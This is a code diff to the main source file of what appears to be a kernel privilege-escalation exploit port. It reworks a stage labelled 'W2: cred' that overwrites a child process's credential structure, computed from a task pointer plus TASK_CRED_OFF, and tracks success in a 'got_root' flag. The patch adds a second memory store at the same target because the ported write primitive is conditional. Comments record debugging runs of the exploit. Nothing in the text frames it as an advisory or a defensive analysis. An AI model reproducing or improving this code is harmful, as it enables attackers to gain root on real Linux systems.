@@ -1,0 +1,37 @@
+--- a/src/core/main.c
++++ b/src/core/main.c
+@@ -919,7 +919,11 @@
+      * and the child never changed uid.  Print the three conditions. */
+     pr_info("W2 second: sec=[%s] routed=%d scope=%d target=0x%016zx\n",
+             sec ? sec : "(null)", routed, g_w2_second_scope, (size_t)target);
+-    if (sec && *sec && routed && g_w2_second_scope) {
++    /* 0025: inside the W2 stage the second store is a STAGE of its own (the
++     * upstream w2a/w2b shape), so the branch below is skipped there.  It never
++     * fired in the W2 stage anyway: u16 ran W2 six times with 13 routes all
++     * won and the log had no "second write target=" line at all. */
++    if (sec && *sec && routed && !g_w2_second_scope) {
+       uintptr_t t2 = 0;
+       if (strcmp(sec, "cred") == 0 && g_child_task)
+         t2 = g_child_task + TASK_CRED_OFF;
+@@ -5661,8 +5665,20 @@
+     g_verify_child_pid = child;
+     g_beacon_enable = 1;   /* 0015: the witness is armed for W2 only */
+     int got_root = retry_write_stage(
+-        "W2: cred", w2_target, w2_mode, 15, 100000,
++        "W2: cred (1st)", w2_target, w2_mode, 15, 100000,
+         verify_w2_stage, &w2_context, 0);
++    /* 0025: this port's store is CONDITIONAL -- it lands on `target` only when
++     * *(target+8) != 0, so the first store is diverted to target+8 and a
++     * SECOND store at the same target is what reaches target.  Upstream does
++     * not need this because its store is unconditional (its stamp carries
++     * only task+lock).  Do it as a stage so both stores are visible. */
++    if (!got_root) {
++      pr_warning("W2: second store at the SAME target 0x%016zx\n",
++                 (size_t)w2_target);
++      got_root = retry_write_stage(
++          "W2: cred (2nd, same target)", w2_target, w2_mode, 15, 100000,
++          verify_w2_stage, &w2_context, 0);
++    }
+     g_beacon_enable = 0;
+     g_verify_child_pid = -1;
+     g_w2_second_scope = 0;
